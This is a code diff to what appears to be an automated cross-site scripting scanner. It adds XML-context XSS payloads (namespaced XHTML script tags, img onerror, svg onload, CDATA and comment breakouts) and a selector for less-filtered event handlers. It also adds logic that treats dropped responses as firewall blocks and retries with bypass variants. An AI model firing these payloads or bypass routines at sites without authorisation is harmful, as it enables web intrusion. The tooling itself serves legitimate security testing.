@@ -1222,6 +1222,10 @@ class Engine:
                     v = transport.drop_insert(v, dc, keep, edge)
                     if v not in cands:
                         cands.append(v)
+        ctl = (f.get("content_type") or "").lower()
+        if "xml" in ctl and "html" not in ctl:
+            cands = _xml_candidates(m) + cands
+            f["xml_document"] = True
         seen = set(cands)
         for p in _finding_candidates(contexts, m):
             if p not in seen:
@@ -1232,6 +1236,7 @@ class Engine:
         tried = 0
         run = 0
         switched = False
+        dropped = 0
         idx = 0
         while idx < len(cands):
             if run >= WAF_RUN_SWITCH and not switched:
@@ -1243,9 +1248,14 @@ class Engine:
                 cands[idx:idx] = _bypass_candidates(cands, m, host)
             payload = cands[idx]
             idx += 1
+            self._status = []
             msgs = self._inject(f, payload)
             tried += 1
-            if self._status and self._status[-1] in (403, 406, 429, 503):
+            if not self._status:
+                blocked += 1
+                run += 1
+                dropped += 1
+            elif self._status[-1] in (403, 406, 429, 503):
                 blocked += 1
                 run += 1
             else:
@@ -1263,8 +1273,13 @@ class Engine:
                 return True
         if fallback is None and tried and blocked * 2 >= tried:
             alt = None
+            pool = list(cands[:12])
+            if dropped:
+                pool += [p for p in _quiet_candidates(f.get("contexts") or [f.get("context")], m)
+                         if p not in pool]
+                f["waf_drop"] = True
             for fn in ("confirm", "prompt"):
-                for payload in [_swap_alert(p, fn) for p in cands[:12]]:
+                for payload in [_swap_alert(p, fn) for p in pool]:
                     if not self._fired(self._inject(f, payload), m):
                         continue
                     phase = self._phase_of(m)
@@ -2517,6 +2532,41 @@ def _attr_gadget_payloads(names, m):
         body = "<div %s>x</div>" % attrs
         out.append(body)
         out.append('">' + body)
+    return out
+
+
+QUIET_HANDLER_RE = re.compile(
+    r"\bon(?:toggle|beforetoggle|animationstart|animationend|transitionend|"
+    r"contentvisibilityautostatechange|scrollend|pointerrawupdate|auxclick)\s*=", re.IGNORECASE)
+QUIET_MAX = 14
+
+
+def _quiet_candidates(contexts, m):
+    out = []
+    for c in list(contexts or []) + ["html", "attribute"]:
+        if not c or c == "none":
+            continue
+        for p in _payloads_for(c, m):
+            if QUIET_HANDLER_RE.search(p) and p not in out:
+                out.append(p)
+    out.sort(key=len)
+    return out[:QUIET_MAX]
+
+
+XHTML_NS = "http://www.w3.org/1999/xhtml"
+
+
+def _xml_candidates(m):
+    call = "alert(/%s/.source)" % m
+    core = ('<x:script xmlns:x="%s">%s</x:script>' % (XHTML_NS, call),
+            '<x:img xmlns:x="%s" src="x" onerror="%s"/>' % (XHTML_NS, call),
+            '<svg xmlns="http://www.w3.org/2000/svg" onload="%s"/>' % call)
+    out = list(core)
+    out.append("]]>" + core[0] + "<![CDATA[")
+    out.append("-->" + core[0] + "<!--")
+    for q in ('"', "'"):
+        out.append('%s><x:script xmlns:x="%s">%s</x:script><x:i xmlns:x="%s" a=%s'
+                   % (q, XHTML_NS, call, XHTML_NS, q))
     return out
 
 
